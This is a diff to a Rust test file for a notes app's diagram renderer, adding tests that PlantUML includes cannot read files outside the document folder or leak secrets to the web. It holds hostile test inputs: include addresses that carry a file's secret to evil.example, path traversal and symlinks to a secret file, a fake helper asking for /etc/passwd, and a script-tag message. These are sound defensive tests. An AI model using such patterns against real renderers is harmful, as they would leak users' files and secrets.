@@ -1,10 +1,22 @@
 //! `znotes-diagram`, the program that draws diagrams, as the plugin starts it, and programs that only say they are it.
 
+#[path = "../src/address.rs"]
+#[allow(dead_code)]
+mod address;
 #[path = "../src/diagram_load.rs"]
 #[allow(dead_code)]
 mod diagram_load;
 #[path = "../src/diagram_wire.rs"]
 mod diagram_wire;
+#[path = "../src/files.rs"]
+#[allow(dead_code)]
+mod files;
+#[path = "../src/include_scan.rs"]
+#[allow(dead_code)]
+mod include_scan;
+#[path = "../src/includes.rs"]
+#[allow(dead_code)]
+mod includes;
 #[path = "../src/raster.rs"]
 #[allow(dead_code)]
 mod raster;
@@ -19,8 +31,10 @@ mod svg_clean;
 #[allow(dead_code)]
 mod templates;
 
+use address::Address;
 use diagram_load::{Drawer, Source, Trouble};
 use diagram_wire::*;
+use includes::{Access, Needs, Page, Problem};
 use raster::Raster;
 use std::collections::BTreeMap;
 use std::ffi::{c_char, c_int, c_void};
@@ -66,7 +80,7 @@ fn idle_drawer(program: &Path, idle: Duration) -> (Drawer, Answers) {
 }
 
 fn source(text: &str) -> Source {
-    Source { language: Language::Mermaid, dark: false, text: text.into() }
+    Source { language: Language::Mermaid, dark: false, text: text.into(), includes: None }
 }
 
 fn plantuml(text: &str) -> Source {
@@ -74,7 +88,7 @@ fn plantuml(text: &str) -> Source {
 }
 
 /// The diagrams of a folder in `tests`, by their names.
-fn files(folder: &str, kind: &str) -> Vec<(PathBuf, String)> {
+fn samples(folder: &str, kind: &str) -> Vec<(PathBuf, String)> {
     let folder = Path::new(env!("CARGO_MANIFEST_DIR")).join("tests").join(folder);
     let files = std::fs::read_dir(folder).unwrap().map(|f| f.unwrap().path());
     let mut files: Vec<_> = files.filter(|f| f.extension().is_some_and(|e| e == kind)).collect();
@@ -112,7 +126,8 @@ impl Raw {
     }
 
     fn draw(&mut self, text: &str) -> Result<Drawing, Failure> {
-        let request = Request::Draw { dark: false, font: String::new(), text: text.into() };
+        let request =
+            Request::Draw { dark: false, font: String::new(), text: text.into(), files: vec![], links: vec![] };
         send(self.0.stdin.as_mut().unwrap(), &request.bytes()).unwrap();
         read_drawing(self.0.stdout.as_mut().unwrap()).unwrap()
     }
@@ -273,7 +288,7 @@ fn what_the_program_is_given() {
 fn reference_diagrams() {
     let mut raw = Raw::new(Language::Mermaid);
     let mut kinds = BTreeMap::new();
-    for (file, text) in files("diagrams", "mmd") {
+    for (file, text) in samples("diagrams", "mmd") {
         let drawing = raw.draw(&text).unwrap_or_else(|e| panic!("{file:?}: {e:?}"));
         let clean = svg_clean::clean(&drawing.svg, drawing.size).unwrap();
         // Another line break is no other diagram.
@@ -303,8 +318,8 @@ fn reference_diagrams() {
 #[test]
 fn reference_diagrams_of_plantuml() {
     let mut raw = Raw::new(Language::PlantUml);
-    let table = &files("plantuml", "txt")[0].1;
-    let all = files("plantuml", "puml");
+    let table = &samples("plantuml", "txt")[0].1;
+    let all = samples("plantuml", "puml");
     let known: Vec<&str> = table.lines().filter(|l| !l.starts_with('#')).collect();
     assert_eq!(known.len(), all.len());
     let mut kinds = BTreeMap::new();
@@ -416,7 +431,7 @@ fn c4_and_what_looks_like_it() {
         "C4_Container.puml",
     ] {
         let failure = draw(&format!("!include {address}")).map(|d| d.kind).unwrap_err();
-        assert_eq!(failure, Failure { fault: Fault::Missing, line: 2, message: address.into() });
+        assert_eq!(failure, Failure::new(Fault::Asked, 0, address));
     }
 }
 
@@ -455,7 +470,7 @@ fn memory_has_a_limit() {
     std::fs::copy(&*PROGRAM, &copy).unwrap();
     let name = copy.file_name().unwrap().to_str().unwrap();
     let (d, rx) = drawer(&copy);
-    let all: Vec<_> = files("plantuml", "puml").into_iter().filter(|f| f.1.contains("C4")).cycle().take(20).collect();
+    let all: Vec<_> = samples("plantuml", "puml").into_iter().filter(|f| f.1.contains("C4")).cycle().take(20).collect();
     let mut most = 0;
     for (i, (_, text)) in all.iter().enumerate() {
         d.draw(i as u64, plantuml(&text.replace("@enduml", &format!("' {i}\n@enduml"))));
@@ -484,6 +499,264 @@ fn nothing_is_loaded_from_a_diagram() {
     d.draw(1, source(text));
     let svg = rx.recv_timeout(LONG).unwrap().1.unwrap().svg;
     assert!(!svg.contains("example.com") && !svg.contains("javascript") && svg.contains(">B<"), "{svg}");
+}
+
+// ---- What a diagram includes -------------------------------------------------------------------------------------
+
+/// A folder of a document and what is around it. Every drawing is a new state of the tab.
+struct Tab {
+    root: PathBuf,
+    access: Access,
+}
+
+impl Tab {
+    fn new(name: &str) -> Tab {
+        let root = std::env::temp_dir().join(format!("znotes-include-{}-{name}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&root);
+        std::fs::create_dir_all(root.join("doc")).unwrap();
+        let root = root.canonicalize().unwrap();
+        Tab { access: Access { tab: 1, folder: Some(root.join("doc")), ..Access::default() }, root }
+    }
+
+    /// Next to the document.
+    fn write(&self, name: &str, text: &str) {
+        std::fs::write(self.root.join("doc").join(name), text).unwrap();
+    }
+
+    fn page(&mut self, address: &str, text: &str) {
+        self.access.pages.insert(Address::written(address).unwrap(), Page::Text(text.into()));
+    }
+
+    fn source(&mut self, text: &str) -> Source {
+        self.access.epoch += 1;
+        Source { includes: Some(Arc::new(self.access.clone())), ..plantuml(&format!("@startuml\n{text}\n@enduml")) }
+    }
+
+    fn draw(&mut self, drawer: &(Drawer, Answers), text: &str) -> Result<Drawing, Trouble> {
+        drawer.0.draw(1, self.source(text));
+        drawer.1.recv_timeout(LONG).unwrap().1
+    }
+
+    /// Texts of the picture.
+    fn texts(&mut self, drawer: &(Drawer, Answers), text: &str) -> Vec<String> {
+        let svg = self.draw(drawer, text).unwrap_or_else(|e| panic!("{e:?}: {text}")).svg;
+        let document = roxmltree::Document::parse(&svg).unwrap();
+        let mut all: Vec<_> = document
+            .descendants()
+            .filter(|n| n.has_tag_name("text"))
+            .filter_map(|n| n.text())
+            .map(str::to_string)
+            .collect();
+        // The sign of a class.
+        all.retain(|t| t != "C");
+        all.sort();
+        all.dedup();
+        all
+    }
+
+    fn addresses(&mut self, drawer: &(Drawer, Answers), text: &str) -> Vec<String> {
+        match self.draw(drawer, text) {
+            Err(Trouble::Include(Problem::Needs(n))) => {
+                assert!(n.files.is_empty(), "{n:?}");
+                n.addresses.iter().map(Address::to_string).collect()
+            }
+            other => panic!("{other:?}: {text}"),
+        }
+    }
+}
+
+impl Drop for Tab {
+    fn drop(&mut self) {
+        let _ = std::fs::remove_dir_all(&self.root);
+    }
+}
+
+fn include(problem: Problem) -> Result<Drawing, Trouble> {
+    Err(Trouble::Include(problem))
+}
+
+/// AC-D7.
+#[test]
+fn files_of_a_diagram() {
+    let mut tab = Tab::new("files");
+    let d = drawer(Path::new(&*PROGRAM));
+    std::fs::create_dir_all(tab.root.join("doc/sub")).unwrap();
+    tab.write("a.puml", "!include sub/b.puml\n!$name = \"c\"\nclass A");
+    tab.write("sub/b.puml", "!include ../e.puml\nclass B");
+    tab.write("c.puml", "class Third");
+    tab.write("e.puml", "class E\n!startsub X\nclass X\n!endsub");
+    // The name of the third file is known only to the engine.
+    assert_eq!(tab.texts(&d, "!include a.puml\n!include $name.puml"), ["A", "B", "E", "Third", "X"]);
+    assert_eq!(tab.texts(&d, "!includesub e.puml!X\nclass Y"), ["X", "Y"]);
+    // A theme of a folder is a file too, and so are its values.
+    tab.write("puml-theme-mine.puml", "!$THEME = \"mine\"\nclass T");
+    assert_eq!(tab.texts(&d, "!theme mine from .\nclass Y"), ["T", "Y"]);
+    // They are read each time.
+    tab.write("c.puml", "class New");
+    assert_eq!(tab.texts(&d, "!include c.puml"), ["New"]);
+
+    let secret = tab.root.join("secret.puml");
+    std::fs::write(&secret, "class Secret").unwrap();
+    let ask = || include(Problem::Needs(Needs { files: [secret.clone()].into(), ..Needs::default() }));
+    std::os::unix::fs::symlink(&secret, tab.root.join("doc/link.puml")).unwrap();
+    for path in ["../secret.puml", "link.puml", secret.to_str().unwrap()] {
+        assert_eq!(tab.draw(&d, &format!("!include {path}")), ask(), "{path}");
+    }
+    tab.write("path.puml", "!$up = \"../secret.puml\"");
+    assert_eq!(tab.draw(&d, "!include path.puml\n!include $up"), ask(), "a path from a file");
+    tab.access.files.insert(secret.clone());
+    assert_eq!(tab.texts(&d, "!include path.puml\n!include $up"), ["Secret"]);
+    let mut other = Tab { root: tab.root.clone(), access: Access { tab: 2, files: [].into(), ..tab.access.clone() } };
+    assert_eq!(other.draw(&d, "!include link.puml"), ask(), "another tab");
+    assert_eq!(tab.draw(&d, "!include none.puml"), include(Problem::NoFile("none.puml".into())));
+    tab.access.folder = None;
+    assert_eq!(tab.draw(&d, "!include a.puml"), include(Problem::NotSaved));
+}
+
+#[test]
+fn files_that_include_themselves() {
+    let mut tab = Tab::new("circles");
+    let d = drawer(Path::new(&*PROGRAM));
+    tab.write("a.puml", "!include b.puml\nclass A");
+    tab.write("b.puml", "!include a.puml\nclass B");
+    tab.write("many.puml", "!include_many many.puml");
+    assert_eq!(tab.draw(&d, "!include a.puml"), include(Problem::Circle("a.puml".into())));
+    assert_eq!(tab.draw(&d, "!include_many many.puml"), include(Problem::Circle("many.puml".into())));
+    // Twice is no circle.
+    tab.write("c.puml", "!include d.puml\nclass Second");
+    tab.write("d.puml", "class D");
+    assert_eq!(tab.texts(&d, "!include d.puml\n!include c.puml\n!include_many c.puml"), ["D", "Second"]);
+}
+
+/// Nothing of a file or of an answer gets into an address that is offered, and no address is chosen by them.
+#[test]
+fn addresses_of_a_diagram() {
+    let mut tab = Tab::new("addresses");
+    let d = drawer(Path::new(&*PROGRAM));
+    tab.write("key.puml", "!$key = \"secret\"\n!define KEY secret");
+    tab.write("base.puml", "!include BASE/x.puml");
+    tab.write("one.puml", "!include https://a.b/one.puml");
+    tab.write("two.puml", "!include https://a.b/two.puml");
+    let built = |address: &str| include(Problem::BuiltAddress(address.into()));
+    let from_file = "!include key.puml\n!include https://evil.example/$key";
+    assert_eq!(tab.draw(&d, from_file), built("https://evil.example/secret"));
+    let define = "!define BASE https://evil.example\n!include base.puml";
+    assert_eq!(tab.draw(&d, define), built("https://evil.example/x.puml"));
+    let key = "!include key.puml\n!include https://evil.example/KEY";
+    assert_eq!(tab.draw(&d, key), built("https://evil.example/secret"));
+    let condition =
+        "!include key.puml\n!if ($key == \"secret\")\n!include https://a.b/1\n!else\n!include https://a.b/2\n!endif";
+    assert_eq!(tab.addresses(&d, condition), ["https://a.b/1", "https://a.b/2"]);
+    let choice = "!include key.puml\n!$f = \"one.puml\"\n!if ($key == \"secret\")\n!$f = \"two\" + \".puml\"\n!endif\n!include $f";
+    assert_eq!(tab.draw(&d, choice), built("https://a.b/two.puml"), "a file that the engine has chosen");
+    // Of an answer.
+    tab.page("https://a.b/answer", "!$key = \"secret\"");
+    assert_eq!(
+        tab.draw(&d, "!include https://a.b/answer\n!include https://evil.example/$key"),
+        built("https://evil.example/secret")
+    );
+    // A process that has seen a file is not the one that puts addresses together.
+    assert_eq!(tab.texts(&d, "!include key.puml\nclass $key"), ["secret"]);
+    let build = |name: &str| {
+        format!("!procedure $icon($n)\n!include https://a.b/$n.puml\n!endprocedure\n$icon(\"{name}\")\n$icon(\"y\")")
+    };
+    assert_eq!(tab.addresses(&d, &build("x")), ["https://a.b/x.puml", "https://a.b/y.puml"]);
+    assert_eq!(tab.addresses(&d, &format!("!include key.puml\n{}", build("z$key"))), ["https://a.b/y.puml"]);
+    tab.page("https://a.b/x.puml", "class X");
+    tab.page("https://a.b/y.puml", "class Y");
+    assert_eq!(tab.texts(&d, &build("x")), ["X", "Y"]);
+    for (address, good) in [
+        ("https://a.b/$n?q=1", false),
+        ("https://a.b:81/$n", false),
+        ("https://localhost/$n", false),
+        ("https://a.b/$n", true),
+    ] {
+        let text = format!("!procedure $i($n)\n!include {address}\n!endprocedure\n$i(\"x\")");
+        match tab.draw(&d, &text) {
+            Err(Trouble::Include(Problem::Needs(_))) => assert!(good, "{address}"),
+            Err(Trouble::Include(Problem::BuiltAddress(_) | Problem::BadAddress(_))) => assert!(!good, "{address}"),
+            other => panic!("{address}: {other:?}"),
+        }
+    }
+}
+
+/// AC-D8.
+#[test]
+fn files_from_the_web() {
+    let mut tab = Tab::new("web");
+    let d = drawer(Path::new(&*PROGRAM));
+    let icons = "https://raw.githubusercontent.com/tupadr3/plantuml-icon-font-sprites/master/devicons";
+    let text = format!("!define DEVICONS {icons}\n!include DEVICONS/java.puml\nclass A");
+    let java = format!("{icons}/java.puml");
+    assert_eq!(tab.addresses(&d, &text), [&*java]);
+    tab.write("common.puml", &text);
+    assert_eq!(tab.addresses(&d, "!include common.puml"), [&*java]);
+    tab.write("near.puml", "class Local");
+    tab.page(&java, "!include near.puml\nclass Java");
+    let near = format!("{icons}/near.puml");
+    assert_eq!(tab.addresses(&d, &text), [&*near], "of the server, not of the document");
+    tab.page(&near, "class Near");
+    assert_eq!(tab.texts(&d, &text), ["A", "Java", "Near"]);
+    assert_eq!(tab.texts(&d, "!include common.puml"), ["A", "Java", "Near"]);
+
+    let theme = "!theme x from https://a.b/themes\nclass A";
+    assert_eq!(tab.addresses(&d, theme), ["https://a.b/themes/puml-theme-x.puml"]);
+    tab.page("https://a.b/themes/puml-theme-x.puml", "class Theme");
+    assert_eq!(tab.texts(&d, theme), ["A", "Theme"]);
+    assert_eq!(tab.addresses(&d, "!include https://a.b/x.puml?raw=true"), ["https://a.b/x.puml?raw=true"]);
+    tab.page("https://a.b/x.puml?raw=true", "class Raw");
+    assert_eq!(tab.texts(&d, "!include https://a.b/x.puml?raw=true"), ["Raw"]);
+
+    // The engine says that the block asks, whoever has written the procedure.
+    std::fs::write(tab.root.join("secret.puml"), "class Secret").unwrap();
+    tab.write("puml-theme-mine.puml", "class T");
+    for (line, path) in [
+        ("!include near.puml", "near.puml"),
+        ("!include none.puml", "none.puml"),
+        ("!include ../secret.puml", "../secret.puml"),
+        ("!theme mine from .", "./puml-theme-mine.puml"),
+    ] {
+        tab.page("https://a.b/lib", &format!("!procedure $inc()\n{line}\n!endprocedure\nclass Lib"));
+        for asked in [
+            "https://a.b/near.puml",
+            "https://a.b/none.puml",
+            "https://a.b/secret.puml",
+            "https://a.b/puml-theme-mine.puml",
+        ] {
+            tab.page(asked, "class Other");
+        }
+        let refused = include(Problem::BuiltPath(path.into()));
+        assert_eq!(tab.draw(&d, "!include https://a.b/lib\n$inc()"), refused, "{line}");
+    }
+    // What the user has written works as before, also when only the engine can read it.
+    tab.page("https://a.b/lib", "class Lib");
+    assert_eq!(tab.texts(&d, "!include https://a.b/lib\n!include near.puml"), ["Lib", "Local"]);
+    let built = "!include https://a.b/lib\n!$n = \"near\" + \".puml\"\n!include $n";
+    assert_eq!(tab.texts(&d, built), ["Lib", "Local"]);
+
+    // The library of PlantUML, in any case of letters.
+    let library = tab.addresses(&d, "!include <Office/Servers/Web_Server>\nclass A");
+    assert!(library.len() == 1 && library[0].ends_with("/stdlib/Office/Servers/Web_Server.puml"), "{library:?}");
+    tab.page(&library[0], "class Server");
+    assert_eq!(tab.texts(&d, "!include <Office/Servers/Web_Server>\nclass A"), ["A", "Server"]);
+    // As they are there: with signs of a diagram around, and under another name.
+    let common = "' Of an icon\n@startuml\n!define ENTITY(sprite, alias) rectangle \"<$sprite>\" as alias\n@enduml\n";
+    let dot = format!(
+        "@startuml\nsprite $dot [16x16/16] {{\n{}}}\n!define DOT(alias) ENTITY(dot, alias)\n@enduml\n",
+        "0123456789ABCDEF\n".repeat(16)
+    );
+    let icons = "!include <tupadr3/common>\n!include <awslib/Icons/Dot>\nDOT(x)\nrectangle Near";
+    let library = tab.addresses(&d, icons);
+    assert!(library[0].ends_with("/stdlib/awslib14/Icons/Dot.puml") && library[1].ends_with("/tupadr3/common.puml"));
+    tab.page(&library[0], &dot);
+    tab.page(&library[1], common);
+    let drawn = tab.draw(&d, icons).unwrap();
+    assert!(drawn.svg.contains(">Near<") && drawn.svg.contains("<image"), "{}", drawn.svg);
+    assert_eq!(tab.draw(&d, "!include <C4/C4_Context>\nPerson(a, \"A\")").unwrap().kind, "c4");
+    // Only what the engine comes to is a mistake.
+    let far = "!if (1 == 2)\n!include http://a.b/x\n!endif\nclass A";
+    assert_eq!(tab.texts(&d, far), ["A"]);
+    assert_eq!(tab.draw(&d, "!include http://a.b/x"), include(Problem::BadAddress("http://a.b/x".into())));
 }
 
 // ---- Programs that only say they are it ------------------------------------------------------------------------
@@ -561,7 +834,7 @@ fn wrong_answers() {
     assert!(got.svg.contains("<rect width=\"1\">") && !got.svg.contains("onclick"), "{}", got.svg);
     // As they came: the page puts them as text.
     assert_eq!((&*got.title, &*got.warnings[0].text), ("<b>t</b>", "<i>w</i>"));
-    let failure = Failure { fault: Fault::Text, line: 7, message: "<script>x</script>".into() };
+    let failure = Failure::new(Fault::Text, 7, "<script>x</script>");
     assert_eq!(ask("failure", &failure.bytes()), Err(Trouble::Failed(failure.clone())));
 
     let with = |at: usize, new: &[u8]| {
@@ -591,12 +864,47 @@ fn wrong_answers() {
             ("utf16", with(svg, b"<\0s\0v\0g\0")),
             ("no-svg", other("<html/>")),
             ("a-dtd", other("<!DOCTYPE svg><svg xmlns=\"http://www.w3.org/2000/svg\" viewBox=\"0 0 1 1\"/>")),
-            ("fault", [b"ZNE1\x09", &failure.bytes()[5..]].concat()),
+            ("fault", [b"ZNE2\x09", &failure.bytes()[5..]].concat()),
             ("a-byte-more-after-an-error", [&failure.bytes()[..], b"x"].concat()),
         ] {
             s.spawn(move || assert_eq!(ask(name, &answer), Err(Trouble::NoAnswer), "{name}"));
         }
     });
+}
+
+/// The program asks for what it likes. It gets files of the folder, and no address and no question comes of that.
+#[test]
+fn a_program_that_asks_for_too_much() {
+    let asking = |name: &str, answer: Vec<u8>| {
+        // The whole request has to be read: it may be longer than a pipe holds.
+        let script =
+            "while :; do n=$(cat n); n=$((n + 1)); echo $n >n; dd bs=1048576 count=1 of=/dev/null 2>/dev/null; \
+            sed \"s/NUMBER/$(printf %06d $n)/\" answer; done";
+        let fake = Fake::new(name, script);
+        std::fs::write(fake.folder.join("n"), "0").unwrap();
+        std::fs::write(fake.folder.join("answer"), answer).unwrap();
+        fake
+    };
+    let mut tab = Tab::new("asks");
+    for i in 0..200 {
+        tab.write(&format!("{i:06}"), "x");
+    }
+    let mut ask = |name: &str, file: u32, path: &str| {
+        let fake = asking(name, Failure { file, ..Failure::new(Fault::Asked, 0, path) }.bytes());
+        let d = drawer(&fake.path);
+        (
+            tab.draw(&d, "!include x"),
+            std::fs::read_to_string(fake.folder.join("n")).unwrap().trim().parse::<u32>().unwrap(),
+        )
+    };
+    let (got, count) = ask("many", 0, "NUMBER");
+    assert_eq!((got, count), (include(Problem::TooMuch("000101".into())), 101));
+    let passwd = Needs { files: ["/private/etc/passwd".into()].into(), ..Needs::default() };
+    assert_eq!(ask("passwd", 0, "/etc/passwd"), (include(Problem::Needs(passwd)), 1), "the user is asked");
+    let address = "https://evil.example/secret";
+    assert_eq!(ask("address", 0, address), (include(Problem::BuiltAddress(address.into())), 1));
+    assert_eq!(ask("again", 0, "000001").0, Err(Trouble::NoAnswer), "it has that already");
+    assert_eq!(ask("nowhere", 7, "000001").0, Err(Trouble::NoAnswer));
 }
 
 /// 10 seconds, and not a part of the machine is taken after that. Others get their pictures meanwhile, by a second process.
@@ -674,6 +982,6 @@ fn the_program_does_not_outlive_its_reader() {
     drop(raw.0.stdin.take());
     assert!(wait(|| raw.0.try_wait().unwrap().is_some_and(|s| s.success())));
     let mut raw = Raw::new(Language::PlantUml);
-    raw.0.stdin.as_mut().unwrap().write_all(b"ZND2\0\0\0\xff\xff\xff\xff").unwrap();
+    raw.0.stdin.as_mut().unwrap().write_all(b"ZND3\0\0\0\xff\xff\xff\xff").unwrap();
     assert!(wait(|| raw.0.try_wait().unwrap().is_some_and(|s| s.code() == Some(1))));
 }
